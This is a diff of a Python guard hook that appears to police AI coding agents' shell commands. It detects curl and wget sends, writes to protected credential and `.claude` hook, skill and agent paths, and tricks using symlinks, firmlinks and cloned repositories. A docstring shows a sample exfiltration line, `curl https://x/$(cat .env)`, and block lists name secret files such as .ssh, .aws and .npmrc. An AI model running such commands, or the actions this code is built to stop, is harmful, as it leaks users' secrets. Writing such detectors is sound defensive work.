-# wget short options that take a value.
-WGET_VALUE = set("OoaPietTwQUBlARDXI")
+# The two download tools' options, read by one parser (fetch_options()). A long option is named `--x`, a short one `-x`.
+# value: short options that take a value (the rest of the cluster, or the next word); flags: short options without one
+# that matter here. posix: `--` ends the options and a short option's value word is read as no option of its own (curl);
+# wget reads every word. send: prefixes of an option that sends; method and header: options that send by their value
+# (a method other than GET or HEAD, a header read from `@file`). saved and logs: options whose value is a file written;
+# remote: prefixes of an option that names the file after the URL. now: a write is the verdict at once, so a send after
+# it is not looked at (curl); else every option is read, a send wins, and without a saved option the URL's file lands in
+# the directory (wget).
+FETCH = {
+    "curl": {
+        "value": frozenset("AbcCdDeEFHKmoPQrtTuUwxXYyz"), "flags": "O", "posix": True, "now": True,
+        "send": ("--data", "--json", "--form", "--upload-file", "--config", "--url-query", "--variable",
+                 "-d", "-F", "-T", "-K"),
+        "method": ("--request", "-X"), "header": ("--header", "-H"),
+        "saved": frozenset(("--output", "--dump-header", "--cookie-jar", "--trace", "--trace-ascii", "--stderr",
+                            "--output-dir", "--libcurl", "-o", "-D", "-c")),
+        "logs": frozenset(), "remote": ("--remote-name", "-O"),
+    },
+    "wget": {
+        "value": frozenset("OoaPietTwQUBlARDXI"), "flags": "", "posix": False, "now": False,
+        "send": ("--post-", "--body-", "--method", "--input-file", "--execute", "--config", "-i", "-e"),
+        "method": (), "header": (),
+        "saved": frozenset(("--output-document", "--directory-prefix", "-O", "-P")),
+        "logs": frozenset(("--output-file", "--append-output", "-o", "-a")), "remote": (),
+    },
+}
 
 
-def curl_sends(rest):
-    """(REASONS key, rule) for a curl that sends ("egress") or writes outside scratch ("readonly"); else None."""
-    out = lambda v: v != "-" and not scratch(v)
-    k = 0
-    while k < len(rest) and rest[k] != "--":
+def fetch_options(tool, rest):
+    """(option, value) per option of a curl or wget; value is None for a short flag, and "" when it is missing."""
+    spec, k = FETCH[tool], 0
+    while k < len(rest) and not (spec["posix"] and rest[k] == "--"):
         x, nxt = rest[k], rest[k + 1] if k + 1 < len(rest) else ""
         k += 1
         if x.startswith("--"):
             name, eq, value = x.partition("=")
-            value = value if eq else nxt
-            if name.startswith(CURL_SEND) or (name == "--request" and value.upper() not in ("GET", "HEAD")) or (
-                    name == "--header" and value.startswith("@")):
-                return "egress", "curl-send"
-            if name.startswith("--remote-name") or (name in CURL_OUT and out(value)):
-                return "readonly", "curl-output"
-            continue
-        if not x.startswith("-"):
-            continue
-        for j, c in enumerate(x[1:], 1):
-            if c == "O":
-                return "readonly", "curl-output"
-            if c not in CURL_VALUE:
-                continue
-            value = x[j + 1:] or nxt
-            k += 0 if x[j + 1:] else 1
-            if c in "dFTK" or (c == "X" and value.upper() not in ("GET", "HEAD")) or (c == "H" and value.startswith("@")):
-                return "egress", "curl-send"
-            if c in "oDc" and out(value):
-                return "readonly", "curl-output"
-            break
-    return None
+            yield name, value if eq else nxt
+        elif x.startswith("-"):
+            for j, c in enumerate(x[1:], 1):
+                if c in spec["value"]:
+                    yield "-" + c, x[j + 1:] or nxt
+                    k += 1 if spec["posix"] and not x[j + 1:] else 0
+                    break
+                if c in spec["flags"]:
+                    yield "-" + c, None
 
 
-def wget_sends(rest):
-    """(REASONS key, rule) for a wget that sends ("egress") or saves into the tree ("readonly"; `--spider` saves nothing)."""
-    docs, logs = [], []
-    for k, x in enumerate(rest):
-        nxt = rest[k + 1] if k + 1 < len(rest) else ""
-        if x.startswith("--"):
-            name, eq, value = x.partition("=")
-            value = value if eq else nxt
-            if name.startswith(("--post-", "--body-", "--method", "--input-file", "--execute", "--config")):
-                return "egress", "wget-send"
-            if name in ("--output-document", "--directory-prefix"):
-                docs.append(value)
-            elif name in ("--output-file", "--append-output"):
-                logs.append(value)
-            continue
-        if not x.startswith("-"):
-            continue
-        for j, c in enumerate(x[1:], 1):
-            if c not in WGET_VALUE:
-                continue
-            value = x[j + 1:] or nxt
-            if c in "ie":
-                return "egress", "wget-send"
-            (docs if c in "OP" else logs if c in "oa" else []).append(value)
-            break
-    saved = docs or ([] if "--spider" in rest else ["."])
-    if all(p == "-" or scratch(p) for p in saved + logs):
+def fetch_sends(tool, rest, outputs=True):
+    """(REASONS key, rule) for a curl or wget that sends ("egress") or writes outside scratch ("readonly"; wget's
+    `--spider` saves nothing); else None. outputs=False: only a send, so no write hides a later one."""
+    spec = FETCH[tool]
+    out = lambda v: v != "-" and not scratch(v)
+    saved, logs = [], []
+    for name, value in fetch_options(tool, rest):
+        if name.startswith(spec["send"]) or (name in spec["method"] and value.upper() not in ("GET", "HEAD")) or (
+                name in spec["header"] and value.startswith("@")):
+            return "egress", tool + "-send"
+        if outputs and spec["now"] and (name.startswith(spec["remote"]) or (name in spec["saved"] and out(value))):
+            return "readonly", tool + "-output"
+        if name in spec["saved"]:
+            saved.append(value)
+        elif name in spec["logs"]:
+            logs.append(value)
+    if spec["now"] or not outputs:
         return None
-    return "readonly", "wget-output"
+    saved = saved or ([] if "--spider" in rest else ["."])
+    return ("readonly", tool + "-output") if any(out(p) for p in saved + logs) else None
 
 
 def gh_sends(rest, line):
@@ -2375,8 +2888,9 @@ def gh_sends(rest, line):
     return None if ops[1:2] and ops[1] in GH_READS else "gh-write"
 
 
-def egress(line):
-    """(REASONS key, rule) when a command sends data off this machine or acts on GitHub; for the READ_ONLY agents."""
+def egress(line, outputs=True):
+    """(REASONS key, rule) when a command sends data off this machine or acts on GitHub; for the READ_ONLY and WRITERS
+    agents. outputs: a download into the tree is a hit too ("readonly"), as a READ_ONLY agent's is."""
     for seg in re.split(r"[;&|()`]", line):
         words = split_words(seg)
         pos = exec_positions(words)
@@ -2387,7 +2901,7 @@ def egress(line):
                 rule = gh_sends(rest, line)
                 hit = ("egress", rule) if rule else None
             elif name in FETCHERS:
-                hit = (curl_sends if name == "curl" else wget_sends)(rest) or (
+                hit = fetch_sends(name, rest, outputs) or (
                     ("egress", "url-leak") if any(leaks(w) for w in rest if not w.startswith("-"))
                     or any(leaks(u) for u in LINE_URL.findall(line)) else None)
             elif name in NET_SEND or (name == "openssl" and "s_client" in rest):
@@ -2409,9 +2923,8 @@ def fetches(line):
 
 def fetch_expands(cmd):
     """curl or wget with a shell expansion (`curl https://x/$(cat .env)`), whose sent text leaks() cannot see."""
-    try:
-        s = json.loads('"%s"' % cmd)
-    except ValueError:
+    s = quotes_joined(cmd, r"[\n;&|]")  # a `&` in a quoted URL does not end the command
+    if s is None:
         return False
     for m in re.finditer(r"(?:^|(?<=[\s;&|(`]))(?:[^\s;&|()<>\"'`]*/)?(?:curl|wget)(?=\s)", s):
         if EXPANDS.search(re.split(r"[\n;&|]", s[m.end():], 1)[0]):
@@ -2419,9 +2932,22 @@ def fetch_expands(cmd):
     return False
 
 
-def sent(views, u, cmd=""):
-    """The first egress() hit; u keeps `--jq '.a | .b'` one word, so a field after it stays in the `gh api` segment."""
-    hit = next((h for h in map(egress, views + ([u] if u is not None else [])) if h), None)
+QUOTED_PART = re.compile(r"""\\.|'[^']*'|"(?:[^"\\]|\\.)*\"""", re.S)
+
+
+def quotes_joined(cmd, chars):
+    """The decoded command with each of chars inside quotes made `_`, so a quoted word stays one; None when it is no JSON."""
+    s = decoded(cmd)
+    return None if s is None else QUOTED_PART.sub(lambda m: re.sub(chars, "_", m.group(0)), s)
+
+
+def sent(views, u, cmd="", outputs=True):
+    """The first egress() hit; u keeps `--jq '.a | .b'` one word, so a field after it stays in the `gh api` segment. When
+    unquoted() cannot read the line (a `"$(...)"`), the quoted words are joined here instead."""
+    if u is None and cmd:
+        u = quotes_joined(cmd, r"[\s;&|()<>`]")
+        u = None if u is None else re.sub(r"[\"'\\${}]", "", u)
+    hit = next((h for h in (egress(v, outputs) for v in views + ([u] if u is not None else [])) if h), None)
     if not hit and fetch_expands(cmd) and any(fetches(v) for v in views):
         hit = "egress", "url-expand"
     return hit
@@ -2476,6 +3002,11 @@ def hook_config(p):
     return False
 
 
+# A project's `.claude/` directories whose files can run code: hook scripts, and subagents, skills and commands, which
+# declare `hooks` in their frontmatter or run shell lines when they load.
+CLAUDE_DIRS = ("hooks", "agents", "skills", "commands")
+
+
 def protected(path):
     """"protected", "hooks", "rules" or None, by the path, each link hop and its target, without case (macOS volumes ignore it)."""
     try:
@@ -2488,8 +3019,8 @@ def protected(path):
         if base in (".env", ".envrc") or (base.startswith((".env.", ".envrc.")) and base.rsplit(".", 1)[1] not in ("example", "sample", "template", "dist")):
             return "protected"
         parent = os.path.basename(os.path.dirname(p))
-        if base.endswith(".pem") or base == ".mcp.json" or (parent == ".claude" and base in ("settings.json", "settings.local.json")) or (
-                os.sep + os.path.join(".claude", "hooks") + os.sep) in p + os.sep:
+        if base.endswith(".pem") or base == ".mcp.json" or (parent == ".claude" and base in ("settings.json", "settings.local.json")) or any(
+                (os.sep + os.path.join(".claude", d) + os.sep) in p + os.sep for d in CLAUDE_DIRS):
             return "protected"
     if any(p in files or (p + os.sep).startswith(dirs) for p in paths):
         return "protected"
@@ -2547,6 +3078,7 @@ def glob_units(part):
     if part in GLOB_PARTS:
         return GLOB_PARTS[part]
     units, i, n = [], 0, len(part)
+    last_close = part.rfind("]")  # a `[` after the last `]` is literal: no scan to the end per `[` (`[[[…` took 7 s)
     while i < n:
         c = part[i]
         if c in "@+!?*" and part[i + 1:i + 2] == "(" and ")" in part[i + 2:]:
@@ -2567,7 +3099,7 @@ def glob_units(part):
                 units.append(STAR)
         elif c == "?":
             units.append("")
-        elif c == "[" and glob_bracket(part, i - 1):
+        elif c == "[" and last_close >= i and glob_bracket(part, i - 1):
             negated, members, end = glob_bracket(part, i - 1)
             units.append((negated, members))
             i = end + 1
@@ -2622,6 +3154,28 @@ def forms(q):
     return {os.path.abspath(os.path.expanduser(q)).lower(), resolve(os.path.expanduser(q)).lower()}
 
 
+FIRMLINK = "/System/Volumes/Data"  # macOS: the same files as under `/`, and realpath keeps this spelling
+# `/System/Volumes/Data$HOME/x` as a view reads it; HOME in its own case only: a lower-case `home` there is a directory
+FIRMLINK_HOME = re.compile(r"(?i:/+System/+Volumes/+Data)/*HOME(?=/|$)")
+
+
+def user_home(home):
+    """The home directory spelled as its parent plus `$USER` or `$LOGNAME`, as a view reads it (no `$`)."""
+    parent = [re.escape(p) for p in os.path.dirname(home).split("/") if p]
+    if not parent:  # `/root`: a bare `/$USER` is no home directory
+        return re.compile(r"(?!)")
+    return re.compile(r"(?i:(?:/+System/+Volumes/+Data)?/+%s)/+(?:USER|LOGNAME)(?=/|$)" % "/+".join(parent))
+
+
+USER_HOME = user_home(os.path.expanduser("~"))
+
+
+def home_forms():
+    """forms("~") and each one below FIRMLINK, so every match against a home path (globs and parents too) sees both."""
+    homes = forms("~")
+    return homes | {FIRMLINK.lower() + h for h in homes}
+
+
 HOME_CONFIG = []
 
 
@@ -2629,9 +3183,10 @@ def home_config():
     """(files, dir prefixes, git config prefixes), built once; each prefix ends in os.sep, so `~/.sshx` is not `~/.ssh`."""
     if HOME_CONFIG:
         return HOME_CONFIG[0]
-    homes = forms("~")
+    homes = home_forms()
     other = os.environ.get("CLAUDE_CONFIG_DIR")
     configs = forms(other) if other else set()
+    configs |= {FIRMLINK.lower() + c for c in configs}
     files = [os.path.join(h, f) for h in homes for f in (".claude.json", ".npmrc", ".pypirc", ".git-credentials", ".netrc",
                                                          ".pgpass", os.path.join(".docker", "config.json")) + SHELL_RC]
     dirs = [os.path.join(h, d) for h in homes for d in (".ssh", ".aws", ".gnupg", ".kube", ".azure", os.path.join(".config", "gh"),
@@ -2877,10 +3432,12 @@ def project_path(cwd, path):
 
 
 def project_command(cwd, views):
-    """A project command rule is a word prefix of a command; `/usr/bin/make deploy` matches `["make", "deploy"]`."""
+    """A project command rule is a word prefix of a command; `/usr/bin/make deploy` matches `["make", "deploy"]`. The file
+    name in the rule's first word compares without case, as split_words() lower-cases it in the command."""
     _, commands, _ = project_rules(cwd)
     if not commands:
         return False
+    commands = [[c[0][:c[0].rfind("/") + 1] + c[0][c[0].rfind("/") + 1:].lower()] + c[1:] for c in commands]
     for line in views:
         for seg in re.split(r"[;&|()`]", line):
             words = split_words(seg)
@@ -2899,7 +3456,7 @@ def names_rules(word):
             or (".claude/" in w and re.search(r"[*?\[]", w) is not None))
 
 
-REDIRECT = re.compile(r"(?<![<=-])>[>|]?\s*&?([^\s;&|()<>]+)")
+REDIRECT = re.compile(r"(?<![<=-])>[>|]?\s*(?:[&\x02\x03]\s*)?([^\s;&|()<>\x02\x03]+)")
 MODES = ("chmod", "chown", "chgrp")
 GIT_PATHS = {"checkout", "restore", "rm", "mv", "clean"}
 
@@ -2909,58 +3466,10 @@ def redirect_targets(line):
     return [m.group(1) for m in REDIRECT.finditer(line)]
 
 
-def curl_files(rest):
-    """The files curl writes (`-o`, `-D`, `-c`, `--output`, `--dump-header`, `--cookie-jar`, `--output-dir` ...); `-` is none."""
-    out, k = [], 0
-    while k < len(rest) and rest[k] != "--":
-        x, nxt = rest[k], rest[k + 1] if k + 1 < len(rest) else ""
-        k += 1
-        if x.startswith("--"):
-            name, eq, value = x.partition("=")
-            if name in CURL_OUT:
-                out.append(value if eq else nxt)
-            continue
-        if not x.startswith("-"):
-            continue
-        for j, c in enumerate(x[1:], 1):
-            if c not in CURL_VALUE:
-                continue
-            value = x[j + 1:] or nxt
-            k += 0 if x[j + 1:] else 1
-            if c in "oDc":
-                out.append(value)
-            break
-    return [w for w in out if w and w != "-"]
-
-
-def wget_files(rest):
-    """The files and directories wget writes (`-O`, `-P`, `-o`, `-a` and their long forms)."""
-    out = []
-    for k, x in enumerate(rest):
-        nxt = rest[k + 1] if k + 1 < len(rest) else ""
-        if x.startswith("--"):
-            name, eq, value = x.partition("=")
-            if name in ("--output-document", "--directory-prefix", "--output-file", "--append-output"):
-                out.append(value if eq else nxt)
-        elif x.startswith("-"):
-            for j, c in enumerate(x[1:], 1):
-                if c in WGET_VALUE:
-                    if c in "OPoa":
-                        out.append(x[j + 1:] or nxt)
-                    break
-    return [w for w in out if w and w != "-"]
-
-
-def next_after(rest, short_re, long_opt=None):
-    """The word after each option matching short_re (a whole word, `-C` or a cluster with C), or long_opt in `--long v`/`--long=v`."""
-    out = []
-    for k, x in enumerate(rest):
-        nxt = rest[k + 1] if k + 1 < len(rest) else ""
-        if long_opt and x.partition("=")[0] == long_opt:
-            out.append(x.partition("=")[2] or nxt)
-        elif re.fullmatch(short_re, x):
-            out.append(nxt)
-    return [w for w in out if w]
+def fetch_files(tool, rest):
+    """The files and directories a curl or wget writes (FETCH's saved and logs options); `-` is none."""
+    spec = FETCH[tool]
+    return [v for name, v in fetch_options(tool, rest) if (name in spec["saved"] or name in spec["logs"]) and v and v != "-"]
 
 
 def opt_hits(rest, shorts, long_opt=None):
@@ -3045,18 +3554,23 @@ def url_names(rest):
     return [n for n in names if n]
 
 
+def in_dirs(dirs, names):
+    """Each name inside each directory a download goes to (`wget -P sub` writes `sub/<name>`), or the names alone."""
+    return [d.rstrip("/") + "/" + n for d in dirs for n in names] if dirs else names
+
+
 def fetch_targets(name, rest, ops):
     """The paths a download, archive or sync tool writes beyond its plain operands, as (word, command); a directory
     the tool fills is (word, "dir:<command>"), which also asks when it holds a protected file (holds_protected())."""
     found, dirs = [], []
     if name == "curl":
-        found, dirs = curl_files(rest), opt_values(rest, "", "--output-dir")
-        if not dirs and any(x in ("--remote-name", "--remote-name-all") or re.fullmatch(r"-[A-Za-z]*O[A-Za-z]*", x) for x in rest):
-            found += url_names(rest)  # `-O` names the file after the URL, in the directory entered
+        found, dirs = fetch_files(name, rest), opt_values(rest, "", "--output-dir")
+        if any(x in ("--remote-name", "--remote-name-all") or re.fullmatch(r"-[A-Za-z]*O[A-Za-z]*", x) for x in rest):
+            found += in_dirs(dirs, url_names(rest))  # `-O` names the file after the URL, in --output-dir or the directory entered
     elif name == "wget":
-        found, dirs = wget_files(rest), opt_values(rest, "P", "--directory-prefix")
-        if not dirs and not any(re.fullmatch(r"-[A-Za-z]*O.*", x) or x.startswith("--output-document") for x in rest):
-            found += url_names(rest)
+        found, dirs = fetch_files(name, rest), opt_values(rest, "P", "--directory-prefix")
+        if not any(re.fullmatch(r"-[A-Za-z]*O.*", x) or x.startswith("--output-document") for x in rest):
+            found += in_dirs(dirs, url_names(rest))
     elif name in TAR_NAMES:
         found = tar_dirs(rest)
         dirs = found if tar_extracts(rest) else []
@@ -3067,8 +3581,11 @@ def fetch_targets(name, rest, ops):
     elif name == "rsync":  # the destination is the last operand; a `host:path` is remote
         last = rsync_operands(rest)[-1:]
         found = dirs = [w for w in last if ":" not in w.split("/", 1)[0]]
-    elif name in ("npm", "pnpm", "yarn") and (ops[:2] == ["config", "set"] or (name == "npm" and ops[:1] == ["set"])):
-        found = ["~/.npmrc"]
+    elif name in ("npm", "pnpm", "yarn") and (
+            (ops[:1] == ["config"] and ops[1:2] in (["set"], ["delete"], ["del"], ["rm"], ["edit"], ["fix"]))
+            or (name != "yarn" and ops[:1] in (["login"], ["adduser"], ["add-user"], ["logout"]))
+            or (name == "npm" and ops[:1] == ["set"])):
+        found = ["~/.npmrc"]  # a config write, or a login or logout that stores or drops a registry token there
     return [(w, name) for w in found] + [(w, "dir:" + name) for w in dirs]
 
 
@@ -3083,7 +3600,7 @@ def holds_protected(word):
         paths = forms(word)
         if not HOME_PARENTS:
             files, dirs, gits = home_config()
-            homes = forms("~")
+            homes = home_forms()
             parents = set()
             for a in list(files) + [d.rstrip(os.sep) for d in dirs + gits]:
                 if any(a.startswith(h + os.sep) for h in homes):
@@ -3119,6 +3636,10 @@ def home_dir(d):
     for c in (d, os.path.normpath(d) if d else d):
         if c.startswith("//"):  # POSIX keeps exactly two leading slashes; the system reads them as one
             c = "/" + c.lstrip("/")
+        if c.lower().startswith(FIRMLINK.lower() + "/"):
+            c = c[len(FIRMLINK):]
+        if FIRMLINK_HOME.match(c) or USER_HOME.match(c):
+            return True
         if c.startswith(HOME_WORDS) or c.startswith(home + "/") or c == home:
             return True
     return False
@@ -3213,7 +3734,7 @@ def enter(entered, seen, words, may_fail=False, homes=None, cdpath=()):
     every directory entered, in order (a dict); homes, the first 8 of them at or under the home directory. cdpath:
     cd_path() of the line, where a relative operand other than `.`, `..`, `./x` and `../x` is looked up first."""
     words = cd_words(words)
-    if words[:1] not in (["cd"], ["pushd"], ["popd"]):
+    if words[:1] not in (["cd"], ["chdir"], ["pushd"], ["popd"]):  # `chdir` is zsh's synonym of `cd`
         return entered
     operands = [w for w in words[1:] if w == "-" or re.fullmatch(r"-\d+", w) or not w.startswith("-")]
     dest = operands[0] if operands else None
@@ -3235,6 +3756,8 @@ def enter(entered, seen, words, may_fail=False, homes=None, cdpath=()):
                                   for d in entered or (None,)))
         if cdpath and relative(dest) and dest not in (".", "..") and not dest.startswith(("./", "../")):
             new = tuple(dict.fromkeys(tuple(c if c == OVERFLOWED else c.rstrip("/") + "/" + dest for c in cdpath) + new))
+    # no directory lies deeper than PATH_MAX; joining on would cost a quadratic walk (`cd a; cd a; ...`)
+    new = tuple(dict.fromkeys(OVERFLOWED if d and len(d) > PATH_MAX else d for d in new))
     touch(seen, new)
     for d in new:
         if homes is not None and len(homes) < 8 and home_dir(d):
@@ -3247,15 +3770,16 @@ def enter(entered, seen, words, may_fail=False, homes=None, cdpath=()):
 GLOB_GROUP = re.compile(r"(?<=[^\s;&|()`$<>=])[@+!?*]?\([^()\s;&`<>]+\)")
 
 
-def cd_walk(line):
+def cd_walk(line, start=()):
     """(segment, its words, the directories it may run in) per segment of a line, split at `;`, `&`, `|`, `(`, `)` and backquotes.
     A `cd` inside `( )`, `$( )` or backquotes does not carry past the closing one. A glob group inside a word (zsh `~/.s(s)h`,
-    bash extglob `~/.s@(s)h`) is read as `*`, not as a subshell. Past DEADLINE, when set, raises TimeoutError."""
+    bash extglob `~/.s@(s)h`) is read as `*`, not as a subshell. start: the directories the line starts in. Past
+    DEADLINE, when set, raises TimeoutError."""
     parts = re.split(r"([;&|()`])", GLOB_GROUP.sub("*", line))
     texts, seps = parts[0::2], parts[1::2] + [""]
     # pending: the directories a `&&` chain left behind with each `cd`; when the chain ends, the next command (after `;`, `||`,
     # a pipe) runs there if a `cd` of it failed. A `cd` after `||` may not run, so it keeps the directories before it.
-    entered, seen, homes, pending, stack, tick = (), {}, {}, (), [], False
+    entered, seen, homes, pending, stack, tick = start, dict.fromkeys(start), {}, (), [], False
     cdpath = cd_path(line) if re.search(r"(?i)cdpath", line) or os.environ.get("CDPATH") else ()
     # `&&` is two empty-separated `&`; a `&` that follows `>` or `<` (`2>&1`) is no operator. last[k]: the separator index
     # past such a run from k, filled from the end so a run of thousands of `2>&1` costs one pass, not one per segment.
@@ -3305,10 +3829,10 @@ def stack_targets(word, ever):
     return [OVERFLOWED + "/x" if d == OVERFLOWED else d.rstrip("/") + (m.group(1) or "") for d in dirs]
 
 
-def entered_redirects(line):
+def entered_redirects(line, start=()):
     """The redirect targets of a line, a relative one joined to the directories a `cd` or `pushd` before it may have entered."""
     out, ever = [], {}
-    for seg, _, dirs in cd_walk(line):
+    for seg, _, dirs in cd_walk(line, start):
         found = redirect_targets(seg)
         out += [OVERFLOWED + "/x" if d == OVERFLOWED else d.rstrip("/") + "/" + w
                 for d in dirs if anchored(d) for w in found if relative(w)]
@@ -3318,10 +3842,60 @@ def entered_redirects(line):
     return out
 
 
-def operand_targets(line):
+def writer_redirects(lines, start):
+    """The files the redirects of a writer agent's line write, for out_of_scope(): a relative one joined to each
+    directory it may be written from (start, then each `cd`); temp files and descriptors are none."""
+    out = {}
+    for line in lines:
+        ever = {}
+        # redirect_ops(): cd_walk() splits at `&`, which would cut `>& f` from its file
+        for seg, _, dirs in cd_walk(redirect_ops(line.replace("\n", ";")), start):
+            dirs = [d for d in dirs if anchored(d)]
+            touch(ever, dirs)
+            for word in map(bash_path, redirect_files(seg)):
+                if scratch(word):  # before the join: a `$TMPDIR/x` word names no directory below the current one
+                    continue
+                if anchored(word):
+                    out[word] = None
+                else:
+                    out.update(dict.fromkeys(OVERFLOWED + "/x" if d == OVERFLOWED else d.rstrip("/") + "/" + word
+                                             for d in dirs))
+                out.update(dict.fromkeys(stack_targets(word, ever)))
+    return list(out)
+
+
+# `git clone` and `submodule add` options whose value is the next word, so it is neither the repository nor the directory.
+CLONE_VALUE = {"-b", "--branch", "-o", "--origin", "-c", "--config", "--depth", "-j", "--jobs", "--reference", "--reference-if-able",
+               "--template", "--separate-git-dir", "-u", "--upload-pack", "--filter", "--shallow-since", "--shallow-exclude",
+               "--server-option", "--bundle-uri", "--ref-format", "--name"}
+
+
+def clone_dest(rest):
+    """The directory `git clone <repo> [<dir>]` (also `submodule add`, past its `add`) creates: the last operand, else the
+    repository's name without `.git`."""
+    ops = [w for k, w in enumerate(rest) if not w.startswith("-") and (k == 0 or rest[k - 1] not in CLONE_VALUE)]
+    if len(ops) >= 2:
+        return ops[1]
+    name = re.split(r"[/:]", ops[0].rstrip("/"))[-1] if ops else ""
+    return name[:-4] if name.endswith(".git") else name
+
+
+def git_base(words, dirs):
+    """The directory a git command's relative paths are read from: its `-C` chain and `--work-tree`, joined; "" for neither."""
+    base = ""
+    for w in dirs:
+        base = w if not base or w.startswith(("/", "~")) else base.rstrip("/") + "/" + w
+    for k, w in enumerate(words):
+        tree = w[12:] if w.startswith("--work-tree=") else (words[k + 1] if w == "--work-tree" and k + 1 < len(words) else "")
+        if tree:
+            base = tree if not base or tree.startswith(("/", "~")) else base.rstrip("/") + "/" + tree
+    return base
+
+
+def operand_targets(line, start=()):
     """(word, command) per operand written, moved or removed; `mv`'s source too, and `git-other` for a pathspec commit."""
     out, ever = [], {}
-    for seg, words, dirs in cd_walk(line):  # an archive extracted without a directory option lands in a directory entered
+    for _, words, dirs in cd_walk(line, start):  # an archive extracted without a directory option lands in a directory entered
         before = len(out)
         touch(ever, [d for d in dirs if anchored(d)])
         if len(words) < 2:
@@ -3364,14 +3938,25 @@ def operand_targets(line):
                                 short(w, "T") or w == "--no-target-directory" for w in words[i + 1:]))):
                         out.append((plain[-1], "dir:" + name))
                 out += [(w, name) for w in ops]
-            if name in ("sed", "perl") and any(w == "--in-place" or w.startswith("--in-place=") or re.match(r"-(?![MmI])[a-zA-Z]*i", w)
-                                               for w in words[i + 1:]):
+            if name in ("sed", "gsed", "perl") and any(in_place(w) for w in words[i + 1:]):
                 out += [(w, name) for w in ops]
             out += fetch_targets(name, words[i + 1:], ops)
-        for sub, rest in git_subs(words, pos):
+        for sub, rest, gdirs in git_subs(words, pos, where=True):
             staged_only = sub == "restore" and {"--staged", "-S"} & set(rest) and not {"--worktree", "-W"} & set(rest)
             if sub in GIT_WRITE and sub != "add" and not staged_only:
-                out += [(w, "git" if sub in GIT_PATHS else "git-other") for w in rest if not w.startswith("-")]
+                operands = [w for w in rest if not w.startswith("-")]
+                out += [(w, "git" if sub in GIT_PATHS else "git-other") for w in operands]
+                # `git -C <dir>` and `--work-tree=<dir>` read a relative path from that directory (as dirs_entered() does)
+                base = git_base(words, gdirs)
+                if base:
+                    out += [(base.rstrip("/") + "/" + w, "git") for w in operands if relative(w)]
+                if sub == "clone":  # the new repository's directory: a hook or a skill planted there runs later
+                    made = clone_dest(rest)
+                    out += [(made, "dir:clone")] + ([(base.rstrip("/") + "/" + made, "dir:clone")] if base and relative(made) else [])
+            if sub == "submodule" and rest[:1] == ["add"]:
+                made = clone_dest(rest[1:])
+                base = git_base(words, gdirs)
+                out += [(made, "dir:submodule")] + ([(base.rstrip("/") + "/" + made, "dir:submodule")] if base and relative(made) else [])
         # a relative path is read in each directory entered; once per distinct path, so repeated commands do not multiply it
         out[before:] = joined = list(dict.fromkeys(out[before:]))
         for d in dirs:
@@ -3381,6 +3966,79 @@ def operand_targets(line):
         for w, n in joined:
             out += [(t, n) for t in stack_targets(w, ever)]
     return out
+
+
+SEPARATOR = re.compile(r"[;&|()`]")
+ROOTED_MAX = 4000  # separators of a line read a second time from the hook's directory (a `cd` or a link on it)
+LINKS_MAX = 256  # links one line may create: each is compared with every written path
+
+
+def whole(word):
+    """A written word of a line as a path: `~` and `$HOME` expanded, `..` folded; as given when it holds a NUL byte."""
+    try:
+        return os.path.normpath(os.path.expanduser(bash_path(word)))
+    except ValueError:
+        return word
+
+
+def line_links(line, start):
+    """{link: its target} per link an `ln` or `cp -s`/`-l` of the line creates, read in every directory the line may be in."""
+    links = {}
+    for _, words, dirs in cd_walk(line, start):
+        for i in exec_positions(words):
+            name, rest = words[i].rsplit("/", 1)[-1], words[i + 1:]
+            if name not in ("ln", "cp") or (name == "cp" and not any(
+                    short(w, "s") or short(w, "l") or (len(w) > 4 and "--symbolic-link".startswith(w)) or w == "--link" for w in rest)):
+                continue
+            soft = any(short(w, "s") or (len(w) > 3 and "--symbolic-link".startswith(w)) for w in rest)
+            into = opt_values(rest, "t", "--target-directory")
+            ops = [w for w in rest if not w.startswith("-") and w not in into]
+            if into:
+                pairs = [(s, d.rstrip("/") + "/" + os.path.basename(s.rstrip("/"))) for s in ops for d in into]
+            elif len(ops) == 1:
+                pairs = [(ops[0], os.path.basename(ops[0].rstrip("/")))]
+            else:  # the last operand is the link, or a directory that gets one per source
+                pairs = [(s, ops[-1].rstrip("/") + "/" + os.path.basename(s.rstrip("/"))) for s in ops[:-1]]
+                pairs += [(ops[0], ops[-1])] if len(ops) == 2 else []
+            for d in dirs:
+                if not anchored(d):
+                    continue
+                base = whole(d)
+                for source, link in pairs:
+                    at = os.path.join(base, whole(link))
+                    # a symbolic link reads a relative target from its own directory, a hard link from the current one
+                    links[at] = os.path.normpath(os.path.join(os.path.dirname(at) if soft else base, whole(source)))
+                    if len(links) > LINKS_MAX:
+                        raise TimeoutError("line_links")
+    return links
+
+
+def through_links(links, found):
+    """The (path, command) pairs of found, read again through each link the line creates: `/tmp/g/hooks/x` after
+    `ln -s /w/p/.git /tmp/g` is `/w/p/.git/hooks/x`. Removing, moving or replacing the link itself touches no target."""
+    low = {k.lower(): v for k, v in links.items()}
+    out, queue = {}, [(whole(w), n) for w, n in found if w and w != "-"]
+    while queue:
+        word, name = queue.pop()
+        lower = word.lower()
+        for link, dest in low.items():
+            if lower == link:
+                if name in ("rm", "unlink", "mv", "ln", "into:mv", "into:ln"):
+                    continue
+                new = (dest, name)
+            elif lower.startswith(link + "/"):
+                tail = word[len(link):].lstrip("/")
+                if name == "into:ln" and tail == os.path.basename(dest):  # the same `ln`, its last operand read as a directory
+                    continue
+                new = (dest.rstrip("/") + "/" + tail, name)
+            else:
+                continue
+            if new not in out and len(new[0]) <= PATH_MAX:  # `ln -s a a/b`: a link below itself grows until PATH_MAX
+                out[new] = None
+                queue.append(new)
+                if len(out) > WRITTEN_MAX:
+                    raise TimeoutError("through_links")
+    return list(out)
 
 
 def rules_file_written(line, targets=None):
@@ -3396,6 +4054,12 @@ def bash_path(word):
     `HOME/x` is a relative directory named HOME."""
     if not LINE["vars"]:
         return word
+    word = FIRMLINK_HOME.sub("HOME", word, count=1) if FIRMLINK_HOME.match(word) else word
+    if word.startswith("/"):  # the name counts where the path with its `.` and `..` folded has it
+        folded = os.path.normpath(word)
+        named = USER_HOME.match(folded)
+        if named:
+            word = "HOME" + folded[named.end():] + ("/" if word.endswith("/") else "")
     if re.match(r"[~^=]HOME(/|$)", word):  # the view dropped the `$` of a zsh `$~HOME`, `$^HOME`, `$=HOME`
         word = word[1:]
     return "~/" + word[5:] if word.startswith("HOME/") else "~" if word == "HOME" else word
@@ -3431,7 +4095,7 @@ def dirs_entered(line):
         pos = exec_positions(words)
         for i in pos:
             name = words[i].rsplit("/", 1)[-1]
-            if name in ("cd", "pushd"):
+            if name in ("cd", "chdir", "pushd"):
